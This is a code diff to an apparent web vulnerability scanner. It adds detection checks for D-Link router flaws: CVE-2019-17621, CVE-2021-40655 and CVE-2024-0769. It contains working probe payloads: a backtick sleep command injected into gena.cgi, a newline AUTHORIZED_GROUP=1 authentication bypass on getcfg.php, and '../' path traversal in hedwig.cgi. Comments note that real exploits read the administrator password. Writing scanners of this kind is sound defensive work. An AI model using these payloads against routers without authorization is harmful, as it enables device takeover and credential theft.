@@ -11,6 +11,8 @@ import (
 	"strings"
 
 	"github.com/adcaudill/yawast2/internal/engine"
+	"github.com/adcaudill/yawast2/internal/httpx"
+	"github.com/adcaudill/yawast2/internal/inject"
 	"github.com/adcaudill/yawast2/pkg/finding"
 )
 
@@ -19,6 +21,10 @@ func init() { engine.Register(DLinkRouter{}) }
 const (
 	ruleDLinkHNAP = "app.dlink.cve-2015-2051"
 	ruleDLinkSOAP = "app.dlink.cve-2018-6530"
+	ruleDLinkGENA = "app.dlink.cve-2019-17621"
+	// CVE-2021-40655 and CVE-2024-0769.
+	ruleDLinkGetcfg = "app.dlink.cve-2021-40655"
+	ruleDLinkHedwig = "app.dlink.cve-2024-0769"
 	// dlinkUPnPPort is where these routers serve UPnP's SOAP and events.
 	dlinkUPnPPort = "49152"
 	hnapAction    = "http://purenetworks.com/HNAP1/GetDeviceSettings"
@@ -41,26 +47,41 @@ var dlinkPage = regexp.MustCompile(`(?i)<title>\s*D-Link|/HNAP1|support\.dlink\.
 //     starts as GetDeviceSettings does. `sleep n` after it is the probe.
 //     Asked wherever a page names D-Link or HNAP (some models' servers
 //     don't name themselves).
+//
 //   - CVE-2018-6530: soap.cgi, on the UPnP port, puts the service in its
 //     query in the shell command that removes its temporary script. The
 //     query isn't decoded, so the command's space is ${IFS}.
 //
+//   - CVE-2019-17621: gena.cgi, on the UPnP port too, puts the service of a
+//     SUBSCRIBE in a shell command. The subscription lasts a second, and
+//     would notify the device itself.
+//
+//   - CVE-2021-40655: getcfg.php reads who's signed in from the request's
+//     own fields: a newline and AUTHORIZED_GROUP=1 after the service's name
+//     is an administrator. The probe reads the clock's settings (exploits
+//     read the password), refused when asked for plainly.
+//
+//   - CVE-2024-0769: hedwig.cgi loads the service named in its XML, however
+//     far "../" climbs, and answers what it writes. The probe loads
+//     getcfg's clock settings, and a file that doesn't exist as a control.
+//
 // The UPnP port (49152) is asked on the target's host when the web
 // interface is the target; it's often reachable only from inside.
-// Validated on the DIR-645 1.04B12 and 1.05B01 (fixed) and the DIR-868L
-// 1.12B04 in test/labs/firmware.
+// Validated on the DIR-645 1.04B12 and 1.05B01 (which fixes HNAP) and the
+// DIR-868L 1.12B04 in test/labs/firmware.
 type DLinkRouter struct{}
 
 func (DLinkRouter) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.dlink-router",
-		Name: "D-Link router command injection (CVE-2015-2051, CVE-2018-6530)",
+		Name: "D-Link router command injection and settings disclosure (CVE-2015-2051, CVE-2018-6530, CVE-2019-17621, CVE-2021-40655, CVE-2024-0769)",
 		Description: "On D-Link routers, puts a sleep in HNAP's SOAPAction header and in the service of the UPnP " +
-			"port's soap.cgi, timed: the answer delayed as asked is the finding. Nothing but sleep runs.",
+			"port's soap.cgi and gena.cgi, timed, and reads the clock's settings from getcfg.php and hedwig.cgi without " +
+			"signing in. Nothing but sleep runs, and no password is read.",
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
-		Tags:          []string{"apps", "dlink", "device", "cmdi", "rce"},
-		Rules:         []string{ruleDLinkHNAP, ruleDLinkSOAP},
+		Tags:          []string{"apps", "dlink", "device", "cmdi", "rce", "disclosure"},
+		Rules:         []string{ruleDLinkHNAP, ruleDLinkSOAP, ruleDLinkGENA, ruleDLinkGetcfg, ruleDLinkHedwig},
 	}
 }
 
@@ -72,6 +93,8 @@ func (DLinkRouter) Run(ctx context.Context, env *engine.Env) error {
 	}
 	if dlink || named {
 		dlinkHNAP(ctx, env)
+		dlinkGetcfg(ctx, env)
+		dlinkHedwig(ctx, env)
 	}
 	if !dlink {
 		return nil
@@ -84,7 +107,8 @@ func (DLinkRouter) Run(ctx context.Context, env *engine.Env) error {
 		if err := ctx.Err(); err != nil {
 			return err
 		}
-		if dlinkSOAP(ctx, env, origin, model) {
+		soap := dlinkSOAP(ctx, env, origin, model)
+		if dlinkGENA(ctx, env, origin, model) || soap {
 			return nil
 		}
 	}
@@ -142,4 +166,94 @@ func dlinkSOAP(ctx context.Context, env *engine.Env, origin, model string) bool 
 		finding.Location{URL: origin + "/soap.cgi", Method: http.MethodPost, Parameter: "service", ParameterIn: "query"},
 		res, ex, map[string]string{"model": model})
 	return true
+}
+
+func dlinkGENA(ctx context.Context, env *engine.Env, origin, model string) bool {
+	service := func(secs int) string { return "`sleep${IFS}" + strconv.Itoa(secs) + "`" }
+	res, ex := sleptFor(ctx, env, func(ctx context.Context, secs int) (*http.Request, error) {
+		req, err := http.NewRequestWithContext(ctx, "SUBSCRIBE", origin+"/", nil)
+		if err != nil {
+			return nil, err
+		}
+		req.URL.Opaque = "/gena.cgi?service=" + service(secs)
+		req.Header.Set("Callback", "<http://127.0.0.1:9/>")
+		req.Header.Set("NT", "upnp:event")
+		req.Header.Set("Timeout", "Second-1")
+		return req, nil
+	})
+	if res == nil {
+		return false
+	}
+	emitSlept(env, ruleDLinkGENA, "the service of a UPnP subscription", service(res.Seconds),
+		finding.Location{URL: origin + "/gena.cgi", Method: "SUBSCRIBE", Parameter: "service", ParameterIn: "query"},
+		res, ex, map[string]string{"model": model})
+	return true
+}
+
+// dlinkTime is the clock's settings, as getcfg writes them.
+var dlinkTime = regexp.MustCompile(`<timezone>[0-9]+</timezone>`)
+
+func dlinkPost(ctx context.Context, env *engine.Env, page, ctype, body string) *httpx.Exchange {
+	req, err := http.NewRequestWithContext(ctx, http.MethodPost, env.Target.ResolveReference(&url.URL{Path: page}).String(), strings.NewReader(body))
+	if err != nil {
+		return nil
+	}
+	req.Header.Set("Content-Type", ctype)
+	if page == "/hedwig.cgi" {
+		req.Header.Set("Cookie", "uid=yawast") // any session's name does
+	}
+	ex, err := env.HTTP.Do(req)
+	if err != nil || ex.Response.StatusCode != http.StatusOK {
+		return nil
+	}
+	return ex
+}
+
+func dlinkGetcfg(ctx context.Context, env *engine.Env) {
+	const page, form = "/getcfg.php", "application/x-www-form-urlencoded"
+	plain := dlinkPost(ctx, env, page, form, "SERVICES=DEVICE.TIME")
+	if plain == nil || !bytes.Contains(plain.Body, []byte("Not authorized")) {
+		return
+	}
+	const probe = "SERVICES=DEVICE.TIME%0aAUTHORIZED_GROUP=1"
+	ex := dlinkPost(ctx, env, page, form, probe)
+	if ex == nil {
+		return
+	}
+	m := dlinkTime.Find(ex.Body)
+	if m == nil {
+		return
+	}
+	ev := ex.Evidence()
+	ev.Payload, ev.Highlight = probe, string(m)
+	ev.Data = map[string]string{"shown": "getcfg.php refused the clock's settings (Not authorized), and answered them with " +
+		"AUTHORIZED_GROUP=1 after a newline; DEVICE.ACCOUNT, which holds the administrator's password, wasn't asked for"}
+	env.Emit(finding.Finding{RuleID: ruleDLinkGetcfg, Confidence: finding.ConfidenceCertain,
+		Location: finding.Location{URL: ex.Request.URL.String(), Method: http.MethodPost, Parameter: "SERVICES", ParameterIn: "body"}, Evidence: ev})
+}
+
+func dlinkHedwig(ctx context.Context, env *engine.Env) {
+	load := func(service string) *httpx.Exchange {
+		return dlinkPost(ctx, env, "/hedwig.cgi", "text/xml", `<?xml version="1.0" encoding="utf-8"?><postxml><module><service>`+
+			service+`</service></module></postxml>`)
+	}
+	const probe = "../../../htdocs/webinc/getcfg/DEVICE.TIME.xml"
+	ex := load(probe)
+	if ex == nil {
+		return
+	}
+	m := dlinkTime.Find(ex.Body)
+	if m == nil {
+		return
+	}
+	control := load("../../../htdocs/webinc/getcfg/" + inject.Letters(8) + ".xml")
+	if control == nil || dlinkTime.Match(control.Body) {
+		return
+	}
+	ev := ex.Evidence()
+	ev.Payload, ev.Highlight = probe, string(m)
+	ev.Data = map[string]string{"shown": "hedwig.cgi loaded another directory's file, and answered the clock's settings it writes, without a sign-in; " +
+		"a file that doesn't exist answered none. DEVICE.ACCOUNT, which holds the administrator's password, wasn't asked for"}
+	env.Emit(finding.Finding{RuleID: ruleDLinkHedwig, Confidence: finding.ConfidenceCertain,
+		Location: finding.Location{URL: ex.Request.URL.String(), Method: http.MethodPost, Parameter: "service", ParameterIn: "body"}, Evidence: ev})
 }
